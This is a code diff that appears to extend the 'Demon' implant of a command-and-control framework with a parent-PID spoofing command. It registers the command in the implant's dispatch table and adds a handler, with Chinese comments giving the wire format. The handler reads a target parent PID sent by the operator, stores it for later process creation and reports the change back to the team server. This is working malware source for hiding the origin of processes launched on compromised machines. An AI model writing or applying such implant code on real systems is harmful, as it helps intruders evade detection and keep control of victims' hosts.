@@ -53,6 +53,7 @@ SEC_DATA DEMON_COMMAND DemonCommands[] = {
         { .ID = DEMON_COMMAND_CHECKIN,                  .Function = CommandCheckin                  },
         { .ID = DEMON_COMMAND_JOB,                      .Function = CommandJob                      },
         { .ID = DEMON_COMMAND_PROC,                     .Function = CommandProc                     },
+        { .ID = DEMON_COMMAND_PROC_PPID_SPOOF,          .Function = CommandProcPpidSpoof            },
         { .ID = DEMON_COMMAND_PROC_LIST,                .Function = CommandProcList                 },
         { .ID = DEMON_COMMAND_FS,                       .Function = CommandFS                       },
         { .ID = DEMON_COMMAND_INLINE_EXECUTE,           .Function = CommandInlineExecute            },
@@ -327,6 +328,35 @@ VOID CommandJob( PPARSER Parser )
         }
     }
 
+    PackageTransmit( Package );
+}
+
+/*
+ * 命令 27：PPID 欺骗。
+ *
+ * 载荷：大端 u32，目标父进程 PID；0 表示恢复为真实父进程。
+ * 回包：同样的 u32，团队端据此更新 Agent 信息里的 ProcessPPID。
+ * 只保存配置，真正生效在 ProcessCreate()。
+ */
+VOID CommandProcPpidSpoof( PPARSER Parser )
+{
+    PPACKAGE Package = NULL;
+    UINT32   Ppid    = 0;
+
+    if ( ! Parser || Parser->Length < sizeof( UINT32 ) )
+    {
+        PUTS( "Proc::PpidSpoof: payload too short" )
+        PackageTransmitError( CALLBACK_ERROR_WIN32, ERROR_INVALID_PARAMETER );
+        return;
+    }
+
+    Ppid = ParserGetInt32( Parser );
+    Instance->Config.Process.SpoofPpid = Ppid;
+
+    PRINTF( "Changed parent pid to spoof: %d\n", Ppid )
+
+    Package = PackageCreate( DEMON_COMMAND_PROC_PPID_SPOOF );
+    PackageAddInt32( Package, Ppid );
     PackageTransmit( Package );
 }
 
